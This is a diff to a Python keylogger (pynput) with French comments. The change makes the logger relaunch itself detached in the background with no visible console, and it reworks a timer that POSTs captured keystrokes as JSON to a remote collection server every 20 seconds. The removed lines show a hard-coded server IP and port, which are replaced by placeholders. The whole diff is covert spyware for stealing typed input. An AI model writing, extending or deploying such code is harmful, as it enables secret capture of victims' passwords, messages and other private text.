@@ -1,3 +1,6 @@
+import sys
+import subprocess
+import os
 # Install pynput using the following command: pip install pynput
 # Import the mouse and keynboard from pynput
 from pynput import keyboard
@@ -12,26 +15,62 @@ import threading
 text = ""
 
 # Hard code the values of your server and ip address here.
-ip_address = "109.74.200.23"
-port_number = "8080"
+ip_address = "addresse_ip_du_serveur_de_ecuperation"
+port_number = "Numero_du_port_utiliser par le serveur_de recuperation"
 # Time interval in seconds for code to execute.
-time_interval = 10
+time_interval = 20
+
+def lancer_en_arriere_plan():
+    # Vérifie si le script a déjà été relancé en arrière-plan pour éviter une boucle infinie
+    if "--background" not in sys.argv:
+        if os.name == 'nt':  # Windows
+            # Lance une nouvelle instance sans fenêtre de console
+            subprocess.Popen(
+                [sys.executable] + sys.argv + ["--background"],
+                creationflags=subprocess.DETACHED_PROCESS | subprocess.CREATE_NEW_PROCESS_GROUP
+            )
+        else:  # Linux / macOS
+            # Lance une nouvelle session détachée
+            subprocess.Popen(
+                [sys.executable] + sys.argv + ["--background"],
+                stdout=subprocess.DEVNULL,
+                stderr=subprocess.DEVNULL,
+                start_new_session=True
+            )
+        # Quitte le processus d'origine (la console se libère immédiatement)
+        sys.exit()
+
+# Appeler cette fonction au tout début du script
+lancer_en_arriere_plan()
 
 def send_post_req():
-    try:
-        # We need to convert the Python object into a JSON string. So that we can POST it to the server. Which will look for JSON using
-        # the format {"keyboardData" : "<value_of_text>"}
-        payload = json.dumps({"keyboardData" : text})
-        # We send the POST Request to the server with ip address which listens on the port as specified in the Express server code.
-        # Because we're sending JSON to the server, we specify that the MIME Type for JSON is application/json.
-        r = requests.post(f"http://{ip_address}:{port_number}", data=payload, headers={"Content-Type" : "application/json"})
-        # Setting up a timer function to run every <time_interval> specified seconds. send_post_req is a recursive function, and will call itself as long as the program is running.
-        timer = threading.Timer(time_interval, send_post_req)
-        # We start the timer thread.
-        timer.start()
-    except:
-        print("Couldn't complete request!")
+  global text  # On accède à la variable globale
+  try:
+    # 1. On copie ou isole le texte actuel à envoyer
+    current_text = text
 
+    # Si vous voulez envoyer uniquement le nouveau texte et vider le buffer immédiatement :
+    # (On remet text à vide pour accumuler la suite)
+    text = ""
+
+    # On prépare le payload avec le texte de cette période
+    payload = json.dumps({"keyboardData": current_text})
+
+    # Envoi de la requête POST
+    r = requests.post(
+        f"http://{ip_address}:{port_number}",
+        data=payload,
+        headers={"Content-Type": "application/json"},
+    )
+
+  except:
+    print("Couldn't complete request!")
+    # Optionnel : si l'envoi échoue, vous pouvez remettrent le texte dans 'text' pour ne pas le perdre
+    # text = current_text + text
+
+  # On relance le timer pour le prochain intervalle
+  timer = threading.Timer(time_interval, send_post_req)
+  timer.start()
 # We only need to log the key once it is released. That way it takes the modifier keys into consideration.
 def on_press(key):
     global text
